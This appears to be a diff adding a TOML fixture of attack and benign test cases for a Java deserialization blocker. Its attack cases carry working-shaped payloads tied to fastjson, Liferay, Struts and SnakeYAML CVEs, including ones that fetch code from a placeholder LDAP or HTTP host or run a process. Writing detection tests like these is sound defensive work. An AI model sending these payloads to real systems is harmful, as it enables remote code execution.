@@ -1,0 +1,105 @@
+# Data names a type that is only useful for an attack. It is stopped whoever sent the data, also outside a request.
+
+[[case]]
+name = "object-stream-with-compiled-templates"
+kind = "attack"
+# Whatever carries the stream: a cookie of Shiro, a view of JavaServer Faces, a message, a session in a file
+op = "deserialize"
+args = { class = "com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl" }
+request = { uri = "/invoker/readonly" }
+
+[[case]]
+name = "object-stream-outside-a-request"
+kind = "attack"
+op = "deserialize"
+args = { class = "com.sun.rowset.JdbcRowSetImpl" }
+control = { outside_request = "log" }
+
+[[case]]
+name = "object-stream-with-a-comparator-of-beans"
+kind = "attack"
+op = "deserialize"
+args = { class = "org.apache.commons.beanutils.BeanComparator" }
+stubs = ["org.apache.commons.beanutils.BeanComparator"]
+request = {}
+
+[[case]]
+name = "json-with-a-row-set"
+kind = "attack"
+# fastjson, CVE-2017-18349
+op = "fastjson.parse"
+args = { text = '{"a":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://203.0.113.80/a","autoCommit":true}}' }
+request = { headers = { "Content-Type" = "application/json" }, body = '{"a":{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://203.0.113.80/a","autoCommit":true}}' }
+
+[[case]]
+name = "json-with-a-connection-pool"
+kind = "attack"
+# Liferay, CVE-2020-7961
+op = "fastjson.parse"
+args = { text = '{"@type":"com.mchange.v2.c3p0.WrapperConnectionPoolDataSource","userOverridesAsString":"HexAsciiSerializedMap:aced"}' }
+request = { params = { defaultData = '{"@type":"com.mchange.v2.c3p0.WrapperConnectionPoolDataSource","userOverridesAsString":"HexAsciiSerializedMap:aced"}' } }
+
+[[case]]
+name = "xml-with-a-process"
+kind = "attack"
+# Struts REST, CVE-2017-9805
+op = "xstream.parse"
+args = { text = "{body}" }
+request = { uri = "/orders/3", headers = { "Content-Type" = "application/xml" }, body = "<map><entry><java.lang.ProcessBuilder><command><string>id</string></command></java.lang.ProcessBuilder><string>x</string></entry></map>" }
+
+[[case]]
+name = "yaml-with-a-script-engine"
+kind = "attack"
+# SnakeYAML, CVE-2022-1471
+op = "snakeyaml.parse"
+args = { text = '!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://203.0.113.80/"]]]]' }
+request = { client = "let-in", params = { config = '!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://203.0.113.80/"]]]]' } }
+
+[[case]]
+name = "benign-object-stream-with-a-number"
+kind = "benign"
+op = "deserialize"
+args = { class = "java.lang.Integer" }
+request = {}
+
+[[case]]
+name = "benign-object-stream-with-a-neighbour-of-the-comparator"
+kind = "benign"
+op = "deserialize"
+args = { class = "org.apache.commons.beanutils.BeanMap" }
+stubs = ["org.apache.commons.beanutils.BeanMap"]
+request = {}
+
+[[case]]
+name = "benign-object-stream-with-an-exception-that-chains-begin-with"
+kind = "benign"
+# Alone it does nothing. The class behind it is what gets stopped.
+op = "deserialize"
+args = { class = "javax.management.BadAttributeValueExpException" }
+request = {}
+
+[[case]]
+name = "benign-remote-calls-of-the-program"
+kind = "benign"
+op = "registry.register"
+
+[[case]]
+name = "benign-json-with-a-type"
+kind = "benign"
+op = "fastjson.parse"
+args = { text = '{"@type":"java.util.Date","val":1766620800000}' }
+request = { params = { order = '{"@type":"java.util.Date","val":1766620800000}' } }
+
+[[case]]
+name = "benign-xml"
+kind = "benign"
+op = "xstream.parse"
+args = { text = "{body}" }
+request = { uri = "/orders/3", headers = { "Content-Type" = "application/xml" }, body = "<map><entry><string>note</string><string>java.lang.ProcessBuilder is a class</string></entry></map>" }
+
+[[case]]
+name = "benign-yaml-with-a-type"
+kind = "benign"
+op = "snakeyaml.parse"
+args = { text = "color: !!java.awt.Point { x: 1, y: 2 }\ndocs: javax.script.ScriptEngineManager" }
+request = { params = { config = "color: !!java.awt.Point { x: 1, y: 2 }\ndocs: javax.script.ScriptEngineManager" } }
